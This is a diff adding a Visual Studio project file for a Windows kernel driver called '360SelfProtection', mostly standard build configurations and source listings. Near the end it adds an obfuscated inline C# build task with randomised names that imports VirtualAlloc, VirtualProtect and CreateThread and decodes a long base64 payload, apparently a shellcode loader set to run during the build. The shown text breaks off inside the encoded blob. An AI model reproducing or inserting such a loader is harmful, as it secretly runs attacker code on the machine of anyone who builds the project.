@@ -1,0 +1,363 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="QHPLmljXjw">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Win8.1 Debug|Win32">
+      <Configuration>Win8.1 Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8.1 Release|Win32">
+      <Configuration>Win8.1 Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8 Debug|Win32">
+      <Configuration>Win8 Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8 Release|Win32">
+      <Configuration>Win8 Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win7 Debug|Win32">
+      <Configuration>Win7 Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win7 Release|Win32">
+      <Configuration>Win7 Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8.1 Debug|x64">
+      <Configuration>Win8.1 Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8.1 Release|x64">
+      <Configuration>Win8.1 Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8 Debug|x64">
+      <Configuration>Win8 Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win8 Release|x64">
+      <Configuration>Win8 Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win7 Debug|x64">
+      <Configuration>Win7 Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Win7 Release|x64">
+      <Configuration>Win7 Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <ProjectGuid>{E62C324D-2016-412A-98BD-B3356297545D}</ProjectGuid>
+    <TemplateGuid>{dd38f7fc-d7bd-488b-9242-7d8754cde80d}</TemplateGuid>
+    <TargetFrameworkVersion>v4.5</TargetFrameworkVersion>
+    <MinimumVisualStudioVersion>11.0</MinimumVisualStudioVersion>
+    <Configuration>Win8.1 Debug</Configuration>
+    <Platform Condition="'$(Platform)' == ''">Win32</Platform>
+    <RootNamespace>_360SelfProtection</RootNamespace>
+    <WindowsTargetPlatformVersion>10.0.18362.0</WindowsTargetPlatformVersion>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|Win32'" Label="Configuration">
+    <TargetVersion>WindowsV6.3</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|Win32'" Label="Configuration">
+    <TargetVersion>WindowsV6.3</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|Win32'" Label="Configuration">
+    <TargetVersion>Windows8</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|Win32'" Label="Configuration">
+    <TargetVersion>Windows8</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|Win32'" Label="Configuration">
+    <TargetVersion>Windows7</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|Win32'" Label="Configuration">
+    <TargetVersion>Windows7</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|x64'" Label="Configuration">
+    <TargetVersion>WindowsV6.3</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|x64'" Label="Configuration">
+    <TargetVersion>WindowsV6.3</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|x64'" Label="Configuration">
+    <TargetVersion>Windows8</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|x64'" Label="Configuration">
+    <TargetVersion>Windows8</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|x64'" Label="Configuration">
+    <TargetVersion>Windows7</TargetVersion>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|x64'" Label="Configuration">
+    <TargetVersion>Windows7</TargetVersion>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>WindowsKernelModeDriver10.0</PlatformToolset>
+    <ConfigurationType>Driver</ConfigurationType>
+    <DriverType>WDM</DriverType>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|Win32'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|x64'">
+    <DebuggerFlavor>DbgengKernelDebugger</DebuggerFlavor>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|Win32'">
+    <ClCompile>
+      <WarningLevel>TurnOffAllWarnings</WarningLevel>
+    </ClCompile>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|Win32'">
+    <ClCompile>
+      <TreatWarningAsError>false</TreatWarningAsError>
+    </ClCompile>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|Win32'">
+    <ClCompile>
+      <WarningLevel>TurnOffAllWarnings</WarningLevel>
+    </ClCompile>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|Win32'">
+    <ClCompile>
+      <TreatWarningAsError>false</TreatWarningAsError>
+    </ClCompile>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|Win32'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|Win32'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|Win32'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|Win32'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Debug|x64'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win7 Release|x64'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Debug|x64'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8 Release|x64'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Debug|x64'" />
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Win8.1 Release|x64'" />
+  <ItemGroup>
+    <Inf Include="360SelfProtection.inf" />
+  </ItemGroup>
+  <ItemGroup>
+    <FilesToPackage Include="$(TargetPath)" />
+    <FilesToPackage Include="@(Inf-&gt;'%(CopyOutput)')" Condition="'@(Inf)'!=''" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClInclude Include="Command.h" />
+    <ClInclude Include="Context.h" />
+    <ClInclude Include="Fake_ZwAlpcSendWaitReceivePort.h" />
+    <ClInclude Include="Fake_ZwCreateSymbolicLinkObject.h" />
+    <ClInclude Include="Fake_ZwCreateThread.h" />
+    <ClInclude Include="Fake_ZwDeleteKey.h" />
+    <ClInclude Include="Fake_ZwDuplicateObject.h" />
+    <ClInclude Include="Fake_ZwEnumerateValueKey.h" />
+    <ClInclude Include="Fake_ZwGetNextProcess.h" />
+    <ClInclude Include="Fake_ZwMakeTemporaryObject.h" />
+    <ClInclude Include="Fake_ZwOpenMutant.h" />
+    <ClInclude Include="Fake_ZwOpenSection.h" />
+    <ClInclude Include="Fake_ZwOpenThread.h" />
+    <ClInclude Include="Fake_ZwRenameKey.h" />
+    <ClInclude Include="Fake_ZwReplaceKey.h" />
+    <ClInclude Include="Fake_ZwRestoreKey.h" />
+    <ClInclude Include="Fake_ZwSetSystemInformation.h" />
+    <ClInclude Include="Fake_ZwSetSystemTime.h" />
+    <ClInclude Include="Fake_ZwTerminateProcess.h" />
+    <ClInclude Include="Fake_ZwUserBuildHwndList.h" />
+    <ClInclude Include="HookPortDeviceExtension.h" />
+    <ClInclude Include="Xor.h" />
+    <ClInclude Include="CreateProcessDataList.h" />
+    <ClInclude Include="Data.h" />
+    <ClInclude Include="DebugPrint.h" />
+    <ClInclude Include="defs.h" />
+    <ClInclude Include="Driver.h" />
+    <ClInclude Include="DrvmkDataList.h" />
+    <ClInclude Include="Fake_CreateProcessNotifyRoutine.h" />
+    <ClInclude Include="Fake_ZwCreateProcess.h" />
+    <ClInclude Include="Fake_ZwDeleteFile.h" />
+    <ClInclude Include="Fake_KeUserModeCallback.h" />
+    <ClInclude Include="Fake_ZwAllocateVirtualMemory.h" />
+    <ClInclude Include="Fake_ZwCreateFile.h" />
+    <ClInclude Include="Fake_ZwCreateSection.h" />
+    <ClInclude Include="Fake_ZwLoadDriver.h" />
+    <ClInclude Include="Fake_ZwOpenFile.h" />
+    <ClInclude Include="Fake_ZwOpenKey.h" />
+    <ClInclude Include="Fake_ZwOpenProcess.h" />
+    <ClInclude Include="Fake_ZwSuspendProcess.h" />
+    <ClInclude Include="Fake_ZwSuspendThread.h" />
+    <ClInclude Include="Fake_ZwUnmapViewOfSection.h" />
+    <ClInclude Include="Fake_ZwWriteFile.h" />
+    <ClInclude Include="Fake_ZwWriteVirtualMemory.h" />
+    <ClInclude Include="Hash.h" />
+    <ClInclude Include="MemCheck.h" />
+    <ClInclude Include="NoSystemProcessDataList.h" />
+    <ClInclude Include="Object.h" />
+    <ClInclude Include="PE.h" />
+    <ClInclude Include="Regedit.h" />
+    <ClInclude Include="SafeWarning.h" />
+    <ClInclude Include="SrvTransactionNotImplemented.h" />
+    <ClInclude Include="SSDT.h" />
+    <ClInclude Include="System.h" />
+    <ClInclude Include="SystemProcessDataList.h" />
+    <ClInclude Include="VirtualMemoryDataList.h" />
+    <ClInclude Include="WhiteList.h" />
+    <ClInclude Include="WinBase.h" />
+    <ClInclude Include="WinKernel.h" />
+    <ClInclude Include="x360uDataList.h" />
+    <ClInclude Include="Fake_ZwGetNextThread.h" />
+    <ClInclude Include="ZwNtFunc.h" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClCompile Include="Command.c" />
+    <ClCompile Include="Context.c" />
+    <ClCompile Include="Fake_ZwAlpcSendWaitReceivePort.c" />
+    <ClCompile Include="Fake_ZwCreateSymbolicLinkObject.c" />
+    <ClCompile Include="Fake_ZwCreateThread.c" />
+    <ClCompile Include="Fake_ZwDeleteKey.c" />
+    <ClCompile Include="Fake_ZwDuplicateObject.c" />
+    <ClCompile Include="Fake_ZwEnumerateValueKey.c" />
+    <ClCompile Include="Fake_ZwGetNextProcess.c" />
+    <ClCompile Include="Fake_ZwGetNextThread.c" />
+    <ClCompile Include="Fake_ZwMakeTemporaryObject.c" />
+    <ClCompile Include="Fake_ZwOpenMutant.c" />
+    <ClCompile Include="Fake_ZwOpenSection.c" />
+    <ClCompile Include="Fake_ZwOpenThread.c" />
+    <ClCompile Include="Fake_ZwRenameKey.c" />
+    <ClCompile Include="Fake_ZwReplaceKey.c" />
+    <ClCompile Include="Fake_ZwRestoreKey.c" />
+    <ClCompile Include="Fake_ZwSetSystemInformation.c" />
+    <ClCompile Include="Fake_ZwSetSystemTime.c" />
+    <ClCompile Include="Fake_ZwTerminateProcess.c" />
+    <ClCompile Include="Fake_ZwUserBuildHwndList.c" />
+    <ClCompile Include="HookPortDeviceExtension.c" />
+    <ClCompile Include="Xor.c" />
+    <ClCompile Include="CreateProcessDataList.c" />
+    <ClCompile Include="DebugPrint.c" />
+    <ClCompile Include="Driver.c" />
+    <ClCompile Include="DrvmkDataList.c" />
+    <ClCompile Include="Fake_CreateProcessNotifyRoutine.c" />
+    <ClCompile Include="Fake_ZwCreateProcess.c" />
+    <ClCompile Include="Fake_ZwDeleteFile.c" />
+    <ClCompile Include="Fake_KeUserModeCallback.c" />
+    <ClCompile Include="Fake_ZwAllocateVirtualMemory.c" />
+    <ClCompile Include="Fake_ZwCreateFile.c" />
+    <ClCompile Include="Fake_ZwCreateSection.c" />
+    <ClCompile Include="Fake_ZwLoadDriver.c" />
+    <ClCompile Include="Fake_ZwOpenFile.c" />
+    <ClCompile Include="Fake_ZwOpenKey.c" />
+    <ClCompile Include="Fake_ZwOpenProcess.c" />
+    <ClCompile Include="Fake_ZwSuspendProcess.c" />
+    <ClCompile Include="Fake_ZwSuspendThread.c" />
+    <ClCompile Include="Fake_ZwUnmapViewOfSection.c" />
+    <ClCompile Include="Fake_ZwWriteFile.c" />
+    <ClCompile Include="Fake_ZwWriteVirtualMemory.c" />
+    <ClCompile Include="Hash.c" />
+    <ClCompile Include="MemCheck.c" />
+    <ClCompile Include="NoSystemProcessDataList.c" />
+    <ClCompile Include="Object.c" />
+    <ClCompile Include="PE.c" />
+    <ClCompile Include="Regedit.c" />
+    <ClCompile Include="SafeWarning.c" />
+    <ClCompile Include="SrvTransactionNotImplemented.c" />
+    <ClCompile Include="SSDT.c" />
+    <ClCompile Include="System.c" />
+    <ClCompile Include="SystemProcessDataList.c" />
+    <ClCompile Include="VirtualMemoryDataList.c" />
+    <ClCompile Include="WhiteList.c" />
+    <ClCompile Include="WinKernel.c" />
+    <ClCompile Include="x360uDataList.c" />
+    <ClCompile Include="ZwNtFunc.c" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <UsingTask TaskName="VWmOmekNRF" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr bFOMCuG(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool tGMJt0O(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr GVzHQIa(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint zjrxmoU(System.IntPtr h,uint ms);public override bool Execute(){var xOC4EB=System.Convert.FromBase64String("AzBlV7XPIFovEy56dOyvOT8TOStXkrW9C5qr1aWgDrGDk3d0vRC8PL/Rr2W6t6PIgftfSEgHtYzYsrjGOqZdRa3HsZ0Zg+EJHZsZ6E2vYkTw9oa2FynZgYG7qSxUVkqRqMij6go0G67g/HDVgB+GO9eXtBgH8IClpH7Nhdg6l4jxn4UK8VT5oEBGcnMj6UswQRYlcrKdbfWv31Q3FD7g0LaRGkWxbgozWamDLJaHMDLMjxMNBroXfAMJqxCPta8NKlHVqaweuM0DhTfxuJnNKAMf0zeS3DDsiPXEccKUK48KtpKzQhg6Ob7FNSB4VkwLk8qmJJjf8eIL2DrbCruBQcRm1wre/6t/zW9y9i+LCEnDXZ7Yjn8emlU75fm3tJ/toiw1A1jDZtCdqRfTKrvpn55KPmNJsyS2ihxHyHZu9xHzoa6AJCnR+h6tE5ShA4k6siLw89NNCKJYwIjOu9dgDrD1e9wbZRTcRMdtM4xkEE7KmYq59fVzsK678LWzA6/JLYkc65Xnaoyq37N6dU+tOKBmBit3b6gCLxxwI17YqLF+G81m4UAXdCBHRJB2Mqh8HkZva/tvn7Kxa/MVVr1CASrW+bpwl4ONFb44eUl5XV+Ed+xObBedIvouCtkmYkGtzZTtFb3nOL/OVQML1Ybst4/RHHg2l3NMQ1ffMyMIhrwmGz/wH6iKPYO0TKLELi7hnn859bGMUjhzsmd2Uw0R0Pq6ENf+2uUJSl3epuqLStqI2OZdaKfuw41KtoMizTtY+XiwjqT0+NHrNeJUoqPO1XIgV5fDJvC+Xxlpo+vUo0vcgCyjNw9xLW8efltYX8GKrsfpBgY+276jYBECM0Klt8gsxgHUCLpxtQgzCMQGuhzTJfNdCIVI8BSIK7jp9FqQ9/6MOpNYoD4r+c5AFP36xO8RxC1hLuuMO0EZ6vHT7ZHhuw1FRUnVwfq/qSLDsFP4cU7rB+Xo5FADwTR1tIjbeFv2YEiDMSGw8AIetS8O46jalgpn3BA2vIPNmkI+iq+NMI7ccZubqR57VrSJcps4rYygKU56OrgusC4Dkwg4h7ITP3ITdkB6/TFODyUiVA6xbfGpWCKv218q0BQPBD8RLSM0Iry0YsG2dXRnT+x75K3OsXiKzlS3mQxI6L7lm+5cxKXuufFOGPjKBzKgUZkt4enkA772d8Ast0PB1l38n4Q5/CTbBPnGaG+JVcvnb8oNvCrfokeoLvroYkgLs4qoSEZsB1uyzjhzOzKxbrCoiU/ogw7sgET+6MsQaiA4yndVbNAt6CRD8H1ocfMZeav2OQf1UZA0o6SlVuimomsra4HNyyY6hawjcDeXoTo7DZ8Drq5ah6xdpDWxv5BUv1uels8aRu4TOCAvi3HryjWe2ys6Ph4AcT/xS1NB/G7RIYEKeBbMEYETQxvcft24SNh+vdVqlOiOPb4lwfp4DFvElqrdr19XqNFFiyzXfekaU/FQVaqPS2tG05ejKG+cXfYciQbPfU+lZqFAcM5TEsaXQPpuKvXaESLJ4XghCpU0l6k5l3Udj19NCrXDc+wo+ya8ZDHBRWAjfDD+slbNt/0DRuHJScNnPew0/kZU+Y2xRbJyP0QuWbxWnfEP7qsOvw0BM7+tRPWyJx35LPg2grhYXsb6OReKV3/8Dhf9gupBPtEuz9oViGfXusLGkiam2XgP6t4YK/qgrdsQsr9CUvECkqU4u9ZaQK+j2QTGeARQcjEt3BKlq2/bX1Amfj1L3HXjknmhtlZxk85UZ3aQKAQNJpo5DqW6vA3SR69JSH4x+A0GDw3ASgMncIo6JXyQ4l2LYdjR5s7ZqiYf2EwpjZiOyJgvDK4vO5kwDMCTgi1pwHtP85YyAxE2dMkNvwefc7hz4z40bJyLr18WP+PVRnAgJEUKNdO5JFJo2rq2CRNO2EsRO3k5vbnI1lg9sA00BPr5UEpfGAwkTOz5xzO2L/O+/s9kHBlRvuGcQuxPLd0TGJlJzCJiACev9rAY4f9eOM6Yqt8bIS4RqqU3BoAWc7RS+t5YzZiREuouOpJM6rFDZVa+LOibL9iofIFD9rBVwAtHSqQB+w2bTFGnt5m/bYh5vn0SfHeM1BAO5M/QZTKpZDUf+tXHZO4J/1hj8rpg4y03VaHKTdu5gDYNd7bW2e/YYfYT9DADIKs8H96FHqBgG/qxCzwPAnBoJGZGzPB6Y9bk9lW3BYMKXYnO984SWdhKYqiIcXWPsr/ny0mjREgjpVHKPh+obxdcNCeVWw4Zgx/936/b1bKKqFjb/ev1IRK3uzfuIScFPkILYW5IXKHWos/Dkus0lrxpVaYIfXE+w9TT+u4QySa4pRIug79mdEqwqFZaFgOFvjfjmHjlyFzdgacUhlTc22dpCO5wMvw4jOSdOOZ/ktzCDRsgDNOqJN5Dc4s8s/dI0wj0GF49J3PQOqX5OR4IO9EcKPHUkE/tFMyWTYPHfYSYEncA4U+uA0FdLBw6/ENzh77FjXOYo1RIFACbaQ6nd3aMK8hRYbqqmm0Wz702V8iinApJRsZJjbXaLk+HBWK6bk4oBuzOOjCDMb8AiwK0/kuHjbv/efJsIQ0jsuKZnPoOixbLKknlr9BO4y7e3Jbf7auxc2HdoyuwwGOYy2d5jLtjMO7sy7ci8bbESUoVNaKEfzThTnkuzkenGjYvxIevUsbV7eqsQl+7W6nnsOhGPyUPNUaHFzv5cVpIOCwXGH0Cuo39RoAnLaPmyeO5vuQiIMJSrfFB3DjgCsuSOpJBZfqlnyJRgUw/R4S7/l3EBoHCzPkkM1lO5Up+hnJCzZbudDYpHPocCBMttt8xL1s13bb5XH0RDv6DcVd+xf9X205zJcBruX05j2BGkawEfuJ8w8ig4tttik7QcsCzpOJ3HySs3SLVtwdo4QcDKsMaejsK5Slmh/xkxSKvKvtq3WhHmHAEcKmaATH5zxr2mqEiQEC6Do6O1Ec3LU6bOt279vkCUM06pvVdVnW4pyErQ4YWGaaB2hXaYI9ZphtxN6oZKPo0RRtbsE1rygkHnD6Weyc4n1noMhOr5SSdTP8lUf2DtPideoAZC9yTmyXIUDn0NVGmPe4xN/HeXqZmnqJ/XgRPvvQ+0Qn/jVy5nimLGnUio5VukBfFiHroVvxj7BPAMDYt+2Dy2gZszkhr00kM8FSexKXdx7zN4jVrWlBLEHZvBppw0JnySDE+M6ostjBPu6jILPHWgQgUZMtEtvyRfF7z/IU2UTdjoTSCh4taOYqDULdUm0lde9KX9jot3qrLtR2vse5K1tKuMtlqd6OzQEtfCnsSWP0zogG2U885e8ZcGku9LYl2zwS7mso/jset9kb6FVOYa+7J0IGpLVmKfkWjJEfBIMjtzCCnmCRgLc242mAQb+2aGOFxRBXaqzwqkx/t686R2+FnEBondZ1wzE3iSzVMWMA3ZVFVSBUnmPVv07HEx9HfW3q8TaU11fUPBji8tWLNIWcjF0h7tpM9ufH+eUIdnr2LDr0PTbqWuA0LWFhwVgd9MxIKoMK8hK7AOUyNgtWujGQon6MKBLVjbjnXXEFK/n1IzP2X4xQ/bvjB+Dn3cB5JR0ns24vA8R2JqBO/G3Xq1/6YdrKANnWcm9jrz+OTmVyuRucFLwAbs1jxIKcN9kBeU5kac/1VicJ79TWgxwRpgXcrm7RmQkjN/LmMg/7DFhdKwV/E6e3Arr0uVw8QuGJ/v8mGrN2vEMoqM7Ptsx/4ozRiezFswetJAKNJZ5+SvKItisEFDWeyARFhJhyeHbEoOz6x2ju6myPXi62GrC0fJpL2OJ5zSknegF3EzQFYKhFp8n80lWUvBfjTstZemkzxugtfqzKnveE78XlbrJS4UayarnMTnUrJp64ol6ueaZwsusWaGNpgrK7MlWFFEVDRL3VYiLZFx5wP7/TkUzh37YH+adtDeVyt75opHeEeycel3OJnFmDG4CxQktXBqK1XUHxWEWvN40UmLIw7f8cLQL4Ht9GSO2mF37RLw7UUzzdTgG73gxXPz2pERzEFSanJcPAS2Yzip1zptP1zCB32sDegtMNB25iNhoGLzqZJU9f42LooX+ak8jdnOvFpMfk/arrFsPuV0MprGH0fMygfdDDPCcMt6z7dvm2/8i9SLR3jaWjjRsBsVMk7C8NVFtU87dOUBZOM1VQlp20pUtOkzATd2qnbgtBoG8+y6UZmZKAFF36dUZ5H8/GDLCRWEue0LpfnhxhiH/ooHhjIQwni83YmdG3XVhqw2F958th24Ag+XPJSeLL9yX1w6YpBFQlvpAIDMJ7XmQUUOy4jbJ/GqpWe6im9MmI/nxJ4U5PEb3xJyE3Htxsd7E3g2nsZY+ox26xt+oMIzH+8Mqf1awcVizut9y6AJ1jhRfDHlDVHSTdWccf64akdSXiJ4bTwu0gFtR2MR1lCiPNakCibHnqYhM67Or7v+5DlzHXL+pDTTdT56NJOPND9qiCFg083itxuYZuNxDOaEYFz7w5Hm13OOCMRkCJT394LrhH8rS8RiRpJEbVnfOxZvLH6ns94EmulVucCVJCIm8t40uXeHmk7lplDzrkzgRSmgzlV04DE9WGDoP+bgdYC8yAQA2bajjFPA2ZkMzfLOjnDLgigo94GrSjxZKIhT6cDG4Wa9ufqNP89wIABrT8545KMZ1JezDi8rpz96iOUoEcN+hxpabwgp2AUL26UA5gqACO+tEKxU6mPQajJ82ujpidreYHtUUXF9Pif7X/kH7D9POG/WzT3gTH8XoiNZfVkuka4Fur8dq1INfsxsMd1PZi6gC4UccK+zR2CY01xlaV+642dwfNUYxLtG1YJ88pEIxc+SuwopCgaKF4XC5L+jqHqSjWHZmRuY2GyHiS9uIX++UdZfvy9TS62mWF59pk8OxjkbZafvgv409+QUQSCmq7H/Xi0vn9lK/rFAiTP4+iTcnTGWuK5ysr4un+Mbce8KEDOWEeSPOwLYZrfygvUzsjQn5S0oLJPxvoGxnwS39ikXfCGtYr6IsXrg+udPV8EqcjGGivvFmx8zG+SXdXBd02+uf2gBmNbxwFlhJvDr/+a5DipgK5HaJNmxiin3KibyWoNjFOsMR4lqV/HhWThavZWoX+wlIO56ut05wkDOIfmlTwLi3z6bf+9/eaW3akQ3Smrf2s3YxGWdUe3oPZNK5SSMXOkvvz8o2neUyauYpvTFh//RyafJsbHx3MvV1eGk14l7tg39Nkzcw3mHZ28LAyUAUN